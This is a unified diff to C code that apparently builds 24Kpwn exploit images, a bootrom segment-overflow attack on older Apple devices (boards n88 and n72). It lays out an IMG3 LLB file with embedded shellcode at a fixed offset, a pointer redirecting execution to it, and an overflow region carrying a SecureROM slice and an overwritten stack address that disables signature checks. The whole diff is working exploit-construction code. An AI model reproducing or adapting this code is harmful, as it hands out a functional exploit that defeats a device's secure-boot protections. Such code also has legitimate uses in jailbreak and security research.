@@ -680,24 +680,26 @@ int container_pwnage(const char *source, const char *output,
   return result;
 }
 
-/* Per-bootrom 24Kpwn parameters; srom is the embedded SecureROM slice. */
+/* Per-bootrom 24Kpwn parameters for the redsn0w/PwnageTool LLB layout. */
 typedef struct {
   const char *board;
-  unsigned int base;
-  unsigned int stack_address;
+  uint32_t base, stack_word;
+  size_t full_size, file_size;
+  /* n72: TYPE is dropped and CERT is stretched to the end of the image. */
+  int drop_type;
   const unsigned char *srom;
   unsigned int srom_len;
   const unsigned char *shellcode;
-  unsigned int shellcode_len;
+  unsigned int shellcode_len, data_word;
 } K24Device;
 
 static const K24Device k24_devices[] = {
-    {"n88", 0x84000000, 0x84033ea4,
+    {"n88", 0x84000000, 0x84033df4, 0x24200, 0x241d0, 0,
      SROM_24KPWN_S5L8920, sizeof(SROM_24KPWN_S5L8920),
-     PAYLOAD_24KPWN_S5L8920, sizeof(PAYLOAD_24KPWN_S5L8920)},
-    {"n72", 0x22000000, 0x2202fe24,
+     PAYLOAD_24KPWN_S5L8920, sizeof(PAYLOAD_24KPWN_S5L8920), 0x34},
+    {"n72", 0x22000000, 0x2202fe24, 0x24100, 0x24100, 1,
      SROM_24KPWN_S5L8720, sizeof(SROM_24KPWN_S5L8720),
-     PAYLOAD_24KPWN_S5L8720, sizeof(PAYLOAD_24KPWN_S5L8720)},
+     PAYLOAD_24KPWN_S5L8720, sizeof(PAYLOAD_24KPWN_S5L8720), 0x30},
 };
 
 static const K24Device *k24_lookup(const char *board) {
@@ -707,14 +709,16 @@ static const K24Device *k24_lookup(const char *board) {
   return NULL;
 }
 
-/* 24Kpwn (0x24000 segment overflow). Port of ipwndfu image3_24Kpwn.exploit(). */
+#define K24_SHELLCODE 0x23000
+#define K24_OVERFLOW 0x24000
+
+/* 24Kpwn (0x24000 segment overflow), keeping the template's tags so restore kernels flash it to NOR. */
 int container_24kpwn(const char *templatePath, const char *payloadPath,
                             const char *output, const char *key, const char *iv,
                             const char *board) {
   const K24Device *dev = k24_lookup(board);
   if (!dev)
     return fail("unknown --24kpwn board (use n88 or n72)");
-  unsigned int shellcode_len = dev->shellcode_len;
   Blob tb = {0}, raw = {0}, out = {0};
   Image m;
   if (read_blob(templatePath, &tb))
@@ -724,76 +728,62 @@ int container_24kpwn(const char *templatePath, const char *payloadPath,
     result = fail("--24kpwn requires an IMG3 LLB template");
   if (!result && read_blob(payloadPath, &raw))
     result = 1;
-  if (!result && raw.n != m.size)
+  if (!result && (raw.n != m.size || m.size < 4))
     result = fail("--24kpwn payload size must equal the LLB DATA size");
   if (!result)
     result = encrypt_hex(raw.p, raw.n, key, iv);
+  if (!result && (dev->shellcode_len < dev->data_word + 4 ||
+                  rd(dev->shellcode + dev->data_word) ||
+                  K24_OVERFLOW + dev->srom_len + 4 != dev->file_size))
+    result = fail("invalid 24Kpwn payload");
   if (result)
     goto done;
 
-  /* SHSH only marks the end of the signed region; its signature is unused. */
-  size_t signed_size = rd(tb.p + 12);
-  if (20 + signed_size + 4 > tb.n ||
-      memcmp(tb.p + 20 + signed_size, "HSHS", 4)) {
-    result = fail("LLB template has no SHSH tag after its signed region");
-    goto done;
-  }
-  size_t overhead = (4 + 12 + 64 + 12 + 12) + shellcode_len;
-  if (0x24000 < overhead + 20 + signed_size + 12) {
-    result = fail("LLB signed region is too large for 24Kpwn");
-    goto done;
-  }
-  size_t padding = 0x24000 - overhead - (20 + signed_size + 12);
-  uint32_t shellcode_address =
-      dev->base + 1 + (uint32_t)(20 + signed_size + 12 + padding);
-
-  size_t data_off = m.off;
-  if (data_off < 20 || data_off + m.size > 20 + signed_size) {
-    result = fail("LLB DATA tag is not inside the signed region");
-    goto done;
-  }
-
-  out.n = 0x24200;
+  out.n = dev->file_size;
   out.p = calloc(1, out.n);
   if (!out.p) {
     result = fail("out of memory");
     goto done;
   }
-  memcpy(out.p, "3gmI", 4);
-  wr(out.p + 4, 0x24200);
-  wr(out.p + 8, 0x241bc);
-  wr(out.p + 12, 0x23f88);
-  memcpy(out.p + 16, "blli", 4);
-  size_t at = 20;
-  memcpy(out.p + at, tb.p + 20, signed_size);
-  memcpy(out.p + at + (data_off - 20), raw.p, m.size);
-  at += signed_size;
-  memcpy(out.p + at, "PK42", 4);
-  wr(out.p + at + 4, (uint32_t)(12 + padding + shellcode_len + 4));
-  wr(out.p + at + 8, (uint32_t)(padding + shellcode_len + 4));
-  memcpy(out.p + at + 12 + padding, dev->shellcode, shellcode_len);
-  wr(out.p + at + 12 + padding + shellcode_len, shellcode_address);
-  at += 12 + padding + shellcode_len + 4;
-  /* Empty SHSH and CERT; 24Kpwn disables the check, so no signature. */
-  memcpy(out.p + at, "HSHS", 4);
-  wr(out.p + at + 4, 12 + 64);
-  wr(out.p + at + 8, 64);
-  at += 12 + 64;
-  memcpy(out.p + at, "TREC", 4);
-  wr(out.p + at + 4, 12);
-  wr(out.p + at + 8, 0);
-  at += 12;
-  /* Overflow tag: SecureROM slice and the overwritten stack slot. */
-  memcpy(out.p + at, "PK42", 4);
-  wr(out.p + at + 4, 12 + 512);
-  wr(out.p + at + 8, 512);
-  memcpy(out.p + at + 12, dev->srom, dev->srom_len);
-  wr(out.p + at + 12 + dev->srom_len, dev->stack_address);
-  at += 12 + 512;
-  if (at != out.n) {
-    result = fail("24Kpwn layout did not reach 0x24200");
+  memcpy(out.p, tb.p, 20);
+  size_t at = 20, dropped = 0, data_at = 0, cert_at = 0;
+  for (size_t i = 0; i < m.count; i++) {
+    const unsigned char *tag = tb.p + m.fields[i][0];
+    size_t len = m.fields[i][1];
+    if (dev->drop_type && !memcmp(tag, "EPYT", 4)) {
+      dropped += len;
+      continue;
+    }
+    if (at + len > K24_SHELLCODE) {
+      result = fail("LLB template is too large for 24Kpwn");
+      goto done;
+    }
+    if (m.fields[i][0] + 12 == m.off)
+      data_at = at + 12;
+    if (!memcmp(tag, "TREC", 4))
+      cert_at = at;
+    memcpy(out.p + at, tag, len);
+    at += len;
+  }
+  if (!data_at || (dev->drop_type && !cert_at) || rd(tb.p + 12) < dropped) {
+    result = fail("LLB template has no DATA or CERT tag");
     goto done;
   }
+  wr(out.p + 4, (uint32_t)dev->full_size);
+  wr(out.p + 8, (uint32_t)(dev->file_size - 20));
+  wr(out.p + 12, rd(tb.p + 12) - (uint32_t)dropped);
+  memcpy(out.p + data_at, raw.p, raw.n);
+  if (dev->drop_type) {
+    wr(out.p + cert_at + 4, (uint32_t)(dev->file_size - cert_at));
+    wr(out.p + cert_at + 8, (uint32_t)(dev->file_size - cert_at - 12));
+  }
+  /* The first DATA word points at the shellcode, which puts it back. */
+  memcpy(out.p + K24_SHELLCODE, dev->shellcode, dev->shellcode_len);
+  memcpy(out.p + K24_SHELLCODE + dev->data_word, out.p + data_at, 4);
+  wr(out.p + data_at, dev->base + K24_SHELLCODE + 1);
+  /* Overflow: SecureROM slice and the overwritten stack slot. */
+  memcpy(out.p + K24_OVERFLOW, dev->srom, dev->srom_len);
+  wr(out.p + K24_OVERFLOW + dev->srom_len, dev->stack_word);
   result = write_blob(output, out.p, out.n);
 done:
   free(out.p);
